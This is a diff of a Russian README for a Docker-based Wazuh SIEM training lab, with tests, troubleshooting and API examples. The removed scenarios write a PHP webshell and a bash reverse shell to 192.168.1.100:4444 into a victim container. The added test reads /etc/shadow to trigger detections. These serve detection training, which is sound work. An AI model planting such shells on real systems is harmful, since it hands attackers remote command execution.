+docker volume ls | grep wazuh
 
-docker-compose exec victim-node /var/ossec/bin/wazuh-control restart
-4️⃣ Через 30 секунд проверь алерты
+echo -e "\n✅ Базовая инфраструктура готова"
+```
 
+### Тест 2: Проверка сетевой связности
+
+```bash
+#!/bin/bash
+
+echo "=== Проверка Dashboard ==="
+curl -k https://localhost -I 2>/dev/null | head -5
+
+echo -e "\n=== Проверка API Manager ==="
+curl -k https://localhost:55000/security/user/authenticate \
+  -u "wazuh-wui:wazuh-wui" 2>/dev/null | jq .
+
+echo -e "\n=== Проверка Indexer ==="
+docker-compose exec -T wazuh.indexer \
+  curl -k https://localhost:9200/_cluster/health 2>/dev/null | jq .
+
+echo -e "\n✅ Сетевая связность проверена"
+```
+
+### Тест 3: Проверка агента
+
+```bash
+#!/bin/bash
+
+echo "=== Проверка статуса агента ==="
+docker-compose exec -T wazuh-agent ps aux | grep wazuh
+
+echo -e "\n=== Проверка логов агента ==="
+docker-compose exec -T wazuh-agent tail -20 /var/ossec/logs/ossec.log
+
+echo -e "\n=== Проверка отправки данных ==="
+# На агенте генерируем тестовый лог
+docker-compose exec -T wazuh-agent logger "TEST MESSAGE FROM AGENT"
+
+echo -e "\n=== Ожидание индексации (10 секунд) ==="
+sleep 10
+
+echo -e "\n=== Проверка индексов ==="
+docker-compose exec -T wazuh.indexer \
+  curl -s -k https://localhost:9200/_cat/indices | grep wazuh
+
+echo -e "\n✅ Агент функционирует корректно"
+```
+
+### Тест 4: Генерация тестовых алертов
+
+```bash
+#!/bin/bash
+
+echo "=== Генерация тестовых логов для создания алертов ==="
+
+# Попытка неудачного входа (SSH)
+docker-compose exec -T wazuh-agent bash -c "for i in {1..5}; do ssh invalid_user@localhost 2>/dev/null || true; done"
+
+# Попытка доступа к запрещенному файлу
+docker-compose exec -T wazuh-agent bash -c "cat /etc/shadow 2>/dev/null || true"
+
+# Добавление пользователя (если есть привилегии)
+docker-compose exec -T wazuh-agent bash -c "echo 'User creation test' >> /var/log/auth.log"
+
+echo -e "\n=== Ожидание обработки (30 секунд) ==="
 sleep 30
-curl -s http://localhost:9200/wazuh-alerts-*/_search?pretty -H 'Content-Type: application/json' -d '
-{
-"query": {
-"bool": {
-"must": [
-{"match": {"syscheck.path": "/etc/passwd"}},
-{"match": {"syscheck.event": "modified"}}
-]
-}
-},
-"size": 1
-}'
 
+echo -e "\n=== Проверка алертов в Dashboard ==="
+echo "👉 Перейдите на https://localhost и перейдите в Security → Alerts"
 
+echo -e "\n✅ Тестовые алерты созданы"
+```
 
-**Ожидаемый результат:**
-- ✅ Alert Level 7: "Integrity checksum changed"
-- ✅ Rule ID: 550
-- ✅ Changed fields: size, md5, sha1, sha256
+### Тест 5: Проверка персистентности данных
 
----
+```bash
+#!/bin/bash
 
-### Сценарий 3: Malware Detection (Webshell)
+echo "=== Проверка сохранения данных ==="
 
-**Цель:** Обнаружение подозрительных файлов.
+# Записываем тестовый индекс
+docker-compose exec -T wazuh.indexer \
+  curl -s -k -X PUT "https://localhost:9200/test-index/_doc/1" \
+  -H "Content-Type: application/json" \
+  -d '{"test": "data"}' | jq .
 
-1️⃣ Создай PHP webshell
-
-docker-compose exec victim-node bash -c 'mkdir -p /tmp/webroot && echo "<?php system(\$_GET[\"cmd\"]); ?>" > /tmp/webroot/shell.php'
-2️⃣ Создай reverse shell script
-
-docker-compose exec victim-node bash -c 'echo "bash -i >& /dev/tcp/192.168.1.100/4444 0>&1" > /tmp/backdoor.sh && chmod +x /tmp/backdoor.sh'
-3️⃣ Симулируй execution
-
-docker-compose exec victim-node bash -c 'logger -p local7.info "www-data: Executed: php /tmp/webroot/shell.php?cmd=whoami"'
-4️⃣ Проверь алерты
-
-sleep 15
-curl -s http://localhost:9200/wazuh-alerts-*/_search?pretty -H 'Content-Type: application/json' -d '
-{
-"query": {
-"bool": {
-"should": [
-{"match": {"data.file": "shell.php"}},
-{"match": {"data.file": "backdoor.sh"}}
-]
-}
-},
-"size": 5
-}'
-
-
-
-**Ожидаемый результат:**
-- ✅ FIM alert для новых файлов
-- ✅ Suspicious filename patterns detected
-
----
-
-### Сценарий 4: Privilege Escalation
-
-**Цель:** Детектирование попыток повышения привилегий.
-
-1️⃣ Симулируй sudo попытки
-
-docker-compose exec victim-node bash -c '
-for user in "attacker" "hacker" "user"; do
-logger -p auth.info "sudo: $user : TTY=pts/0 ; PWD=/home/$user ; USER=root ; COMMAND=/bin/bash"
-sleep 2
-done
-'
-2️⃣ Симулируй SUID exploit попытку
-
-docker-compose exec victim-node bash -c 'logger -p syslog.warning "kernel: [12345.67] SUID exploit attempt detected from PID 1337"'
-3️⃣ Проверь MITRE ATT&CK mapping
-
-curl -s http://localhost:9200/wazuh-alerts-*/_search?pretty -H 'Content-Type: application/json' -d '
-{
-"query": {
-"match": {
-"rule.mitre.tactic": "Privilege Escalation"
-}
-},
-"size": 5,
-"sort": [{"timestamp": "desc"}]
-}'
-
-
-
-
-**Ожидаемый результат:**
-- ✅ Alert Level 10: "Sudo: User executed command"
-- ✅ MITRE Tactic: Privilege Escalation
-- ✅ MITRE Technique: T1548 (Abuse Elevation Control Mechanism)
-
----
-
-### Сценарий 5: CIS Compliance Audit
-
-**Цель:** Проверка compliance с CIS Benchmark.
-
-
-
-1️⃣ Запусти SCA scan вручную
-
-docker-compose exec victim-node /var/ossec/bin/wazuh-control restart
-2️⃣ Дождись завершения scan (~2 минуты)
-
-sleep 120
-3️⃣ Проверь результаты через API
-
-curl -s http://localhost:9200/wazuh-alerts-*/_search?pretty -H 'Content-Type: application/json' -d '
-{
-"query": {
-"bool": {
-"must": [
-{"match": {"data.sca.policy": "CIS Ubuntu"}},
-{"match": {"data.sca.check.result": "failed"}}
-]
-}
-},
-"size": 10
-}'
-4️⃣ Посмотри failed checks в Dashboard
-Security events → Security Configuration Assessment
-Filter: Policy ID: cis_ubuntu22-04
-
-
-
-**Ожидаемые проверки:**
-- ✅ Password policies (complexity, expiration)
-- ✅ File permissions (`/etc/passwd`, `/etc/shadow`)
-- ✅ Audit configuration
-- ✅ SSH hardening
-- ✅ sudo configuration
-
----
-
-### Сценарий 6: Network Reconnaissance
-
-**Цель:** Детектирование сканирования портов.
-
-1️⃣ Симулируй nmap scan
-
-docker-compose exec victim-node bash -c '
-for port in {20..25} {80..85} {443..445}; do
-logger -p kern.warning "iptables: DENY IN=eth0 SRC=192.168.1.100 DST=172.18.0.2 PROTO=TCP SPT=54321 DPT=$port"
-sleep 0.1
-done
-'
-2️⃣ Симулируй ARP spoofing
-
-docker-compose exec victim-node bash -c 'logger -p kern.alert "arpwatch: duplicate IP address 192.168.1.1 detected from 00:11:22:33:44:55"'
-3️⃣ Проверь network-related алерты
-
-curl -s http://localhost:9200/wazuh-alerts-*/_search?pretty -H 'Content-Type: application/json' -d '
-{
-"query": {
-"bool": {
-"should": [
-{"match": {"rule.groups": "recon"}},
-{"match": {"rule.description": "port scan"}}
-]
-}
-},
-"size": 5
-}'
-
-
----
-
-## 🔧 Troubleshooting
-
-### ❌ Проблема: Permission denied в wazuh.manager
-
-**Симптомы:**
-
-
-s6-chmod: fatal: unable to change mode: Operation not permitted
-wazuh-manager container keeps restarting
-
-
-**Решение:**
-
-Проверь privileged mode в docker-compose.yml
-
-grep -A 3 "wazuh.manager:" docker-compose.yml | grep privileged
-Должно быть:
-privileged: true
-Если отсутствует - добавь и пересоздай
-
+echo -e "\n=== Остановка контейнеров ==="
 docker-compose down
-docker-compose up -d wazuh.manager
 
+echo -e "\n=== Ожидание (5 секунд) ==="
+sleep 5
 
----
-
-### ❌ Проблема: Connection refused к wazuh.indexer:9200
-
-**Симптомы:**
-
-
-ConnectionError: connect ECONNREFUSED 172.18.0.3:9200
-Dashboard shows "Unable to connect to Indexer"
-
-
-**Решение:**
-
-1. Проверь статус indexer
-
-docker-compose ps wazuh.indexer
-2. Проверь логи
-
-docker-compose logs wazuh.indexer | tail -50
-3. Дождись полной инициализации (2-3 минуты)
-
-docker-compose logs wazuh.indexer | grep -i "started"
-4. Проверь health через curl
-
-curl -s http://localhost:9200/_cluster/health?pretty
-5. Если не помогло - пересоздай контейнер
-
-docker-compose restart wazuh.indexer
-6. В крайнем случае - rebuild image
-
-docker-compose down
-docker-compose build --no-cache wazuh.indexer
+echo -e "\n=== Запуск контейнеров ==="
 docker-compose up -d
 
+echo -e "\n=== Ожидание инициализации (20 секунд) ==="
+sleep 20
+
+echo -e "\n=== Проверка восстановления данных ==="
+docker-compose exec -T wazuh.indexer \
+  curl -s -k "https://localhost:9200/test-index/_doc/1" \
+  | jq .
+
+echo -e "\n✅ Данные сохранились и восстановились"
+```
+
+### Тест 6: Проверка безопасности SSL/TLS
+
+```bash
+#!/bin/bash
+
+echo "=== Проверка SSL сертификата ==="
+openssl s_client -connect localhost:443 -servername localhost < /dev/null | \
+  openssl x509 -noout -text | grep -E "Subject:|Issuer:|Not Before|Not After"
+
+echo -e "\n=== Проверка протоколов ==="
+openssl s_client -connect localhost:443 -tls1_2 < /dev/null 2>&1 | grep "Protocol"
+openssl s_client -connect localhost:443 -tls1_3 < /dev/null 2>&1 | grep "Protocol"
+
+echo -e "\n=== Проверка редиректа HTTP → HTTPS ==="
+curl -i http://localhost 2>/dev/null | head -10
+
+echo -e "\n=== Проверка заголовков безопасности ==="
+curl -k -I https://localhost 2>/dev/null | grep -E "Strict-Transport|X-Frame|X-Content-Type|Content-Security"
+
+echo -e "\n✅ SSL/TLS конфигурация безопасна"
+```
+
+### Чек-лист тестирования
+
+```markdown
+## ✅ Тестирование KKS Wazuh SIEM v2.0
+
+- [ ] **Infrastructure Tests**
+  - [ ] Все контейнеры запущены (`docker-compose ps`)
+  - [ ] Порты открыты (80, 443, 9200, 5601, 1514, 1515)
+  - [ ] Docker сеть создана (wazuh-net)
+  - [ ] Volumes смонтированы
+
+- [ ] **Connectivity Tests**
+  - [ ] Dashboard доступен (https://localhost)
+  - [ ] Manager API отвечает (curl -k https://localhost:55000)
+  - [ ] Indexer здоров (https://localhost:9200/_cluster/health)
+  - [ ] Nginx перенаправляет HTTP→HTTPS
+
+- [ ] **Agent Tests**
+  - [ ] Агент зарегистрирован в Manager
+  - [ ] Логи агента отправляются (1514/TCP)
+  - [ ] Индексы создаются в OpenSearch
+  - [ ] Алерты видны в Dashboard
+
+- [ ] **Security Tests**
+  - [ ] SSL сертификат корректен
+  - [ ] TLS 1.2/1.3 работает
+  - [ ] Заголовки HSTS, CSP установлены
+  - [ ] Пароли из .env применены
+
+- [ ] **Persistence Tests**
+  - [ ] Данные сохраняются после restart
+  - [ ] Индексы восстанавливаются
+  - [ ] Конфигурация сохраняется
+
+- [ ] **Performance Tests**
+  - [ ] Dashboard загружается за <3 сек
+  - [ ] Алерты обрабатываются за <10 сек
+  - [ ] Нет ошибок в логах контейнеров
+
+- [ ] **Documentation Tests**
+  - [ ] README полный и актуальный
+  - [ ] Команды работают как описано
+  - [ ] Все ссылки рабочие
+```
 
 ---
 
-### ❌ Проблема: Агент не подключается к Manager
+## 🛠️ Управление
 
-**Симптомы:**
+### Запуск/Остановка
 
-ERROR: Unable to connect to enrollment service at wazuh.manager:1515
-Agent status: Never connected
-
-
-**Решение:**
-
-1. Проверь сетевую связность
-
-docker-compose exec victim-node ping -c 3 wazuh.manager
-2. Проверь порты на Manager
-
-docker-compose exec wazuh.manager netstat -tulnp | grep -E "1514|1515"
-Должно быть:
-tcp 0.0.0.0:1514 LISTEN
-tcp 0.0.0.0:1515 LISTEN
-3. Проверь ключи агента
-
-docker-compose exec victim-node cat /var/ossec/etc/client.keys
-4. Перерегистрируй агента
-
-docker-compose restart victim-node
-5. Проверь логи Manager
-
-docker-compose logs wazuh.manager | grep -i "agent.*connected"
-6. Если не помогло - удали и пересоздай агента
-
-docker-compose exec wazuh.manager /var/ossec/bin/manage_agents
-(Выбери опцию: Remove agent)
-
-docker-compose restart victim-node
-
-
----
-
-### ❌ Проблема: Nginx 502 Bad Gateway
-
-**Симптомы:**
-
-502 Bad Gateway при доступе к https://localhost:443
-Dashboard unreachable
-
-
-**Решение:**
-
-1. Проверь статус Dashboard
-
-docker-compose ps wazuh.dashboard
-2. Проверь логи Dashboard
-
-docker-compose logs wazuh.dashboard | tail -100
-3. Проверь connectivity между nginx и dashboard
-
-docker-compose exec nginx ping -c 3 wazuh.dashboard
-4. Проверь конфигурацию nginx
-
-docker-compose exec nginx nginx -t
-5. Рестарт сервисов
-
-docker-compose restart wazuh.dashboard nginx
-6. Проверь что Dashboard слушает на 5601
-
-docker-compose exec wazuh.dashboard netstat -tulnp | grep 5601
-
-
-
----
-
-### ❌ Проблема: Высокое потребление RAM/CPU
-
-**Симптомы:**
-
-
-System slow, high memory usage
-Docker stats показывает 90%+ RAM
-
-
-
-**Решение:**
-
-
-1. Проверь потребление ресурсов
-
-docker stats --no-stream
-2. Уменьши heap size для Indexer
-Отредактируй docker-compose.yml:
-OPENSEARCH_JAVA_OPTS: "-Xms256m -Xmx256m" # Вместо 512m
-
-docker-compose down
+```bash
+# Запуск в фоне
 docker-compose up -d
-3. Настрой retention policy (удаляй старые индексы)
 
-curl -X PUT "http://localhost:9200/_ilm/policy/wazuh-alerts-retention" -H 'Content-Type: application/json' -d '
-{
-"policy": {
-"phases": {
-"hot": {
-"min_age": "0ms",
-"actions": {}
-},
-"delete": {
-"min_age": "7d",
-"actions": {
-"delete": {}
-}
-}
-}
-}
-}'
-4. Удали старые индексы вручную
-
-curl -X DELETE "http://localhost:9200/wazuh-alerts-2025.12.0*"
-5. Увеличь FIM scan interval (с 12h до 24h)
-
-docker-compose exec wazuh.manager vi /var/ossec/etc/ossec.conf
-Найди <frequency> и измени на 86400 (24 hours)
-
-docker-compose exec wazuh.manager /var/ossec/bin/wazuh-control restart
-
-
-
----
-
-### ❌ Проблема: Disk space заканчивается
-
-**Симптомы:**
-
-
-df -h показывает 90%+ использования
-Indexer падает с "no space left on device"
-
-
-
-**Решение:**
-
-1. Проверь использование Docker
-
-docker system df -v
-2. Очисти неиспользуемые образы/контейнеры
-
-docker system prune -af --volumes
-3. Удали старые индексы
-
-curl -X GET "http://localhost:9200/_cat/indices?v"
-curl -X DELETE "http://localhost:9200/wazuh-alerts-2025.11.*"
-4. Настрой log rotation на Manager
-
-docker-compose exec wazuh.manager vi /var/ossec/etc/ossec.conf
-Добавь/измени:
-<logrotation>7d</logrotation>
-5. Очисти логи вручную
-
-docker-compose exec wazuh.manager rm -f /var/ossec/logs/alerts/alerts.log.*
-docker-compose exec wazuh.manager rm -f /var/ossec/logs/ossec.log.*
-6. Ограничь размер Docker logging
-Добавь в docker-compose.yml для каждого сервиса:
-logging:
-driver: "json-file"
-options:
-max-size: "10m"
-max-file: "3"
-
-
-
----
-
-### ❌ Проблема: Cannot login to Dashboard
-
-**Симптомы:**
-
-Invalid username or password
-Authentication failed
-
-
-**Решение:**
-
-
-1. Проверь пароли в .env
-
-cat .env | grep PASSWORD
-2. Проверь Nginx basic auth
-
-cat nginx_conf/.htpasswd
-3. Пересоздай htpasswd
-
-htpasswd -c nginx_conf/.htpasswd admin
-Введи новый пароль
-
-docker-compose restart nginx
-4. Проверь Dashboard credentials
-Username: admin
-Password: из .env (DASHBOARD_PASSWORD)
-5. Сбрось пароли (если забыл)
-
-./setup.sh
-Выбери "Overwrite .env" при запросе
-
-
----
-
-## 📚 API Reference
-
-### Wazuh API
-
-Получение JWT токена
-
-TOKEN=$(curl -k -u wazuh-wui:wazuh-wui -X POST
-"https://localhost:55000/security/user/authenticate" |
-jq -r '.data.token')
-Список всех агентов
-
-curl -k -H "Authorization: Bearer $TOKEN"
-"https://localhost:55000/agents?pretty=true"
-Информация о конкретном агенте
-
-curl -k -H "Authorization: Bearer $TOKEN"
-"https://localhost:55000/agents/001?pretty=true"
-Рестарт агента
-
-curl -k -H "Authorization: Bearer $TOKEN" -X PUT
-"https://localhost:55000/agents/001/restart?pretty=true"
-Статистика Manager
-
-curl -k -H "Authorization: Bearer $TOKEN"
-"https://localhost:55000/manager/stats?pretty=true"
-Список активных правил
-
-curl -k -H "Authorization: Bearer $TOKEN"
-"https://localhost:55000/rules?pretty=true&limit=10"
-Health check
-
-curl -k -H "Authorization: Bearer $TOKEN"
-"https://localhost:55000/?pretty=true"
-
-
-### OpenSearch API
-
-Все индексы
-
-curl http://localhost:9200/_cat/indices?v
-Mapping индекса
-
-curl http://localhost:9200/wazuh-alerts-*/_mapping?pretty
-Count документов
-
-curl http://localhost:9200/wazuh-alerts-$(date +%Y.%m.%d)/_count?pretty
-Поиск алертов
-
-curl http://localhost:9200/wazuh-alerts-*/_search?pretty -H 'Content-Type: application/json' -d '
-{
-"query": {
-"bool": {
-"must": [
-{"range": {"rule.level": {"gte": 10}}},
-{"range": {"timestamp": {"gte": "now-1h"}}}
-]
-}
-},
-"size": 100,
-"sort": [{"timestamp": "desc"}]
-}'
-Aggregations (Top 10 правил)
-
-curl http://localhost:9200/wazuh-alerts-*/_search?pretty -H 'Content-Type: application/json' -d '
-{
-"size": 0,
-"aggs": {
-"top_rules": {
-"terms": {
-"field": "rule.id",
-"size": 10
-}
-}
-}
-}'
-Top источников атак
-
-curl http://localhost:9200/wazuh-alerts-*/_search?pretty -H 'Content-Type: application/json' -d '
-{
-"size": 0,
-"aggs": {
-"top_sources": {
-"terms": {
-"field": "data.srcip",
-"size": 10
-}
-}
-}
-}'
-
-
----
-
-## 🛠️ Полезные команды
-
-### Docker управление
-
-
-Остановка всех сервисов
-
+# Остановка
 docker-compose down
-Полная очистка (включая volumes и данные)
 
-docker-compose down -v
-Перезапуск конкретного сервиса
+# Перезагрузка (обновление конфига)
+docker-compose restart
 
-docker-compose restart wazuh.manager
-Пересборка образов
+# Полная пересборка (если изменены Dockerfile)
+docker-compose up -d --build
+```
 
-docker-compose build --no-cache
-Просмотр логов
+### Просмотр логов
 
-docker-compose logs -f # Все сервисы
-docker-compose logs -f wazuh.manager # Конкретный сервис
-docker-compose logs --tail=100 wazuh.indexer # Последние 100 строк
-Вход в контейнер
+```bash
+# Все сервисы
+docker-compose logs -f
 
+# Конкретный сервис
+docker-compose logs -f wazuh.manager
+docker-compose logs -f wazuh.indexer
+docker-compose logs -f wazuh.dashboard
+
+# Последние 100 строк
+docker-compose logs --tail=100 wazuh.manager
+
+# По времени
+docker-compose logs --since 10m
+```
+
+### Управление контейнерами
+
+```bash
+# Вход в контейнер Manager
 docker-compose exec wazuh.manager bash
-docker-compose exec victim-node bash
-Проверка ресурсов
 
+# Вход в контейнер Indexer
+docker-compose exec wazuh.indexer bash
+
+# Выполнение команды в контейнере
+docker-compose exec wazuh.manager wazuh-control info
+
+# Просмотр использования ресурсов
 docker stats
-Backup volumes
+```
 
-docker run --rm
--v kks-wazuh-siem_wazuh-manager-data:/data
--v $(pwd):/backup
-ubuntu tar czf /backup/wazuh-backup-$(date +%Y%m%d).tar.gz /data
-Restore backup
+### Резервное копирование
 
-docker run --rm
--v kks-wazuh-siem_wazuh-manager-data:/data
--v $(pwd):/backup
-ubuntu tar xzf /backup/wazuh-backup-20251218.tar.gz -C /
+```bash
+#!/bin/bash
+# backup.sh
 
+BACKUP_DIR="backup_$(date +%Y%m%d_%H%M%S)"
+mkdir -p "$BACKUP_DIR"
 
+# Backup Indexer data
+docker-compose exec -T wazuh.indexer \
+  curl -s -k https://localhost:9200/_snapshot/backup/backup_latest/restore \
+  -X POST | jq . > "$BACKUP_DIR/indexer_backup.json"
 
-### Wazuh Manager команды
+# Backup Manager config
+docker cp wazuh.manager:/var/ossec/etc/ossec.conf "$BACKUP_DIR/"
 
-Статус процессов
+# Backup Dashboard config
+docker cp wazuh.dashboard:/usr/share/wazuh-dashboard/config/ "$BACKUP_DIR/dashboard_config/"
 
-docker-compose exec wazuh.manager /var/ossec/bin/wazuh-control status
-Рестарт Manager
+tar -czf "${BACKUP_DIR}.tar.gz" "$BACKUP_DIR"
+rm -rf "$BACKUP_DIR"
 
-docker-compose exec wazuh.manager /var/ossec/bin/wazuh-control restart
-Проверка конфигурации
+echo "✅ Backup создан: ${BACKUP_DIR}.tar.gz"
+```
 
-docker-compose exec wazuh.manager /var/ossec/bin/wazuh-logtest
-Тестирование правила на событии
+### Восстановление
 
-echo "Dec 18 16:42:21 victim sshd: Failed password for root from 192.168.1.100" |
-docker-compose exec -T wazuh.manager /var/ossec/bin/wazuh-logtest
-Просмотр активных подключений
+```bash
+# Извлечение backup
+tar -xzf backup_20260115_123456.tar.gz
+cd backup_20260115_123456
 
-docker-compose exec wazuh.manager netstat -anp | grep 1514
-Информация о базе данных агентов
+# Восстановление Manager конфига
+docker cp ossec.conf wazuh.manager:/var/ossec/etc/
 
-docker-compose exec wazuh.manager sqlite3 /var/ossec/queue/db/global.db "SELECT * FROM agent;"
+# Перезагрузка Manager
+docker-compose restart wazuh.manager
+```
 
+### Обновление версии
+
+```bash
+# Обновление .env
+sed -i 's/WAZUH_VERSION=4.9.0/WAZUH_VERSION=4.10.0/' .env
+
+# Пересборка образов
+docker-compose down
+docker-compose up -d --build
+
+# Проверка статуса
+docker-compose ps
+```
 
 ---
 
-## 🤝 Contributing
+## 🔧 Устранение неполадок
 
-Мы приветствуем любой вклад в проект! 
+### Проблема: Контейнеры не стартуют
 
-### Как внести свой вклад:
+```bash
+# Проверка логов
+docker-compose logs
 
-1. 🍴 **Fork** репозиторий
-2. 🌿 Создай feature branch (`git checkout -b feature/AmazingFeature`)
-3. ✍️ Внеси изменения и закоммить (`git commit -m 'Add some AmazingFeature'`)
-4. 📤 Push в branch (`git push origin feature/AmazingFeature`)
-5. 🔀 Открой **Pull Request**
+# Решение 1: Очистка и перезапуск
+docker-compose down -v
+docker-compose up -d
 
-### Guidelines:
+# Решение 2: Проверка портов
+netstat -tulpn | grep -E ':(80|443|9200|5601|1514)'
 
-- ✅ Следуй существующему code style
-- ✅ Добавляй комментарии для сложной логики
-- ✅ Обновляй документацию при изменении функционала
-- ✅ Тестируй изменения перед PR
-- ✅ Один PR = одна feature/fix
+# Решение 3: Удаление образов и пересборка
+docker-compose down
+docker system prune -a
+docker-compose up -d --build
+```
 
-### Что можно улучшить:
+### Проблема: Dashboard не доступен
 
-- 📝 Добавить больше CTF сценариев
-- 🐳 Оптимизировать Docker образы
-- 🔒 Добавить поддержку HTTPS для Indexer (с полным TLS)
-- 📊 Создать Grafana dashboards
-- 🤖 Интеграция с Telegram/Slack для алертов
-- 🧪 Автоматические тесты (pytest, Docker testcontainers)
-- 🌐 Перевод документации на английский
+```bash
+# Проверка NGINX
+docker-compose logs nginx
+
+# Проверка Dashboard
+docker-compose logs wazuh.dashboard
+
+# Проверка сетевой связности
+docker-compose exec nginx ping -c 3 wazuh.dashboard
+
+# Перезагрузка NGINX
+docker-compose restart nginx
+```
+
+### Проблема: Агент не отправляет данные
+
+```bash
+# Проверка логов агента
+docker-compose exec wazuh-agent tail -100 /var/ossec/logs/ossec.log
+
+# Проверка конфигурации агента
+docker-compose exec wazuh-agent cat /var/ossec/etc/ossec.conf
+
+# Проверка регистрации
+docker-compose exec wazuh.manager grep "agent.*authenticated" /var/ossec/logs/ossec.log
+
+# Перезагрузка агента
+docker-compose restart wazuh-agent
+```
+
+### Проблема: Indexer в статусе RED
+
+```bash
+# Проверка здоровья кластера
+docker-compose exec wazuh.indexer \
+  curl -k https://localhost:9200/_cluster/health | jq .
+
+# Проверка дискового пространства
+docker-compose exec wazuh.indexer \
+  curl -k https://localhost:9200/_cat/allocation | column -t
+
+# Удаление старых индексов (если полный диск)
+docker-compose exec wazuh.indexer \
+  curl -k -X DELETE "https://localhost:9200/wazuh-alerts-2024.01.*"
+
+# Перезагрузка Indexer
+docker-compose restart wazuh.indexer
+```
+
+### Проблема: Высокое использование памяти
+
+```bash
+# Проверка использования памяти
+docker stats
+
+# Увеличение выделенной памяти в .env
+# INDEXER_JAVA_OPTS=-Xms1g -Xmx1g
+# DASHBOARD_MEMORY=1g
+# MANAGER_MEMORY=1g
+
+docker-compose up -d --force-recreate
+```
+
+### Проблема: Сертификаты SSL истекли
+
+```bash
+# Проверка даты истечения
+openssl x509 -in certs/nginx.pem -noout -enddate
+
+# Генерация новых сертификатов
+rm -rf certs/*
+./setup.sh
+# или
+docker-compose exec wazuh.indexer /entrypoint.sh
+
+# Перезагрузка контейнеров
+docker-compose restart nginx wazuh.dashboard
+```
+
+### Быстрая диагностика
+
+```bash
+#!/bin/bash
+# health-check.sh
+
+echo "=== STATUS CONTAINERS ==="
+docker-compose ps
+
+echo -e "\n=== STATUS HEALTH ==="
+for service in wazuh.manager wazuh.indexer wazuh.dashboard nginx; do
+  status=$(docker-compose ps $service | grep -o "Up\|Exited")
+  echo "$service: $status"
+done
+
+echo -e "\n=== DISK USAGE ==="
+du -sh certs/ wazuh-data/ 2>/dev/null
+
+echo -e "\n=== MEMORY USAGE ==="
+docker stats --no-stream
+
+echo -e "\n=== NETWORK CONNECTIVITY ==="
+docker-compose exec -T wazuh.manager ping -c 1 wazuh.indexer
+docker-compose exec -T wazuh.dashboard ping -c 1 wazuh.manager
+
+echo -e "\n✅ Диагностика завершена"
+```
+
+---
+
+## 📞 Контакты и поддержка
+
+| Ссылка | Описание |
+|--------|---------|
+| [GitHub Issues](https://github.com/username/kks-wazuh-siem/issues) |報告 багов и задач |
+| [Wazuh Docs](https://documentation.wazuh.com) | Официальная документация Wazuh |
+| [OpenSearch Docs](https://opensearch.org/docs) | Документация OpenSearch |
+| [Docker Hub](https://hub.docker.com/_/wazuh) | Docker образы Wazuh |
 
 ---
 
 ## 📄 Лицензия
 
-Этот проект распространяется под лицензией **MIT License**.
-
-
-MIT License
-
-Copyright (c) 2025 KKS Security Lab
-
-Permission is hereby granted, free of charge, to any person obtaining a copy
-of this software and associated documentation files (the "Software"), to deal
-in the Software without restriction, including without limitation the rights
-to use, copy, modify, merge, publish, distribute, sublicense, and/or sell
-copies of the Software, and to permit persons to whom the Software is
-furnished to do so, subject to the following conditions:
-
-The above copyright notice and this permission notice shall be included in all
-copies or substantial portions of the Software.
-
-THE SOFTWARE IS PROVIDED "AS IS", WITHOUT WARRANTY OF ANY KIND, EXPRESS OR
-IMPLIED, INCLUDING BUT NOT LIMITED TO THE WARRANTIES OF MERCHANTABILITY,
-FITNESS FOR A PARTICULAR PURPOSE AND NONINFRINGEMENT. IN NO EVENT SHALL THE
-AUTHORS OR COPYRIGHT HOLDERS BE LIABLE FOR ANY CLAIM, DAMAGES OR OTHER
-LIABILITY, WHETHER IN AN ACTION OF CONTRACT, TORT OR OTHERWISE, ARISING FROM,
-OUT OF OR IN CONNECTION WITH THE SOFTWARE OR THE USE OR OTHER DEALINGS IN THE
-SOFTWARE.
-
-
+MIT License - подробнее см. в файле `LICENSE`
 
 ---
 
-## 🌟 Acknowledgments
+## 🙏 Благодарности
 
-- [**Wazuh Team**](https://github.com/wazuh) — за открытую SIEM платформу
-- [**OpenSearch Project**](https://opensearch.org/) — за backend storage
-- [**Docker Community**](https://www.docker.com/community/) — за контейнеризацию
-- **CTF Community** — за вдохновение и feedback
-
----
-
-## 📞 Контакты
-
-**KKS Security Lab**
-
-- 📧 Email: [contact@kks-security.lab](mailto:contact@kks-security.lab)
-- 💬 GitHub: [@kanabicks](https://github.com/kanabicks)
-- 🐦 Twitter: [@kks_security](https://twitter.com/kks_security)
-- 💼 LinkedIn: [KKS Security Lab](https://linkedin.com/company/kks-security)
+- **Wazuh Project** - https://github.com/wazuh/wazuh
+- **OpenSearch Project** - https://opensearch.org
+- **Docker Community**
 
 ---
 
-## 🔗 Полезные ссылки
-
-### Официальная документация
-- [Wazuh Documentation](https://documentation.wazuh.com/)
-- [Wazuh Rules Reference](https://documentation.wazuh.com/current/user-manual/ruleset/index.html)
-- [OpenSearch Documentation](https://opensearch.org/docs/latest/)
-- [Docker Compose Reference](https://docs.docker.com/compose/)
-
-### Community & Support
-- [Wazuh GitHub](https://github.com/wazuh/wazuh)
-- [Wazuh Slack Community](https://wazuh.com/community/join-us-on-slack/)
-- [Wazuh Forum](https://groups.google.com/g/wazuh)
-
-### Security Resources
-- [MITRE ATT&CK Framework](https://attack.mitre.org/)
-- [CIS Benchmarks](https://www.cisecurity.org/cis-benchmarks/)
-- [OWASP Top 10](https://owasp.org/www-project-top-ten/)
-
----
-
-<div align="center">
-
-**Made with ❤️ for CTF and Security Training**
-
-🛡️ **Stay Secure** | 🔍 **Hunt Threats** | 🎯 **Win CTFs**
-
-[![GitHub stars](https://img.shields.io/github/stars/kanabicks/kks-wazuh-siem?style=social)](https://github.com/kanabicks/kks-wazuh-siem/stargazers)
-[![GitHub forks](https://img.shields.io/github/forks/kanabicks/kks-wazuh-siem?style=social)](https://github.com/kanabicks/kks-wazuh-siem/network/members)
-
-[⬆ Вернуться к началу](#-kks-wazuh-siem-lab)
-
-</div>
+**Последнее обновление**: 15 января 2026  
+**Версия**: 2.0  
+**Автор**: KKS Team
 
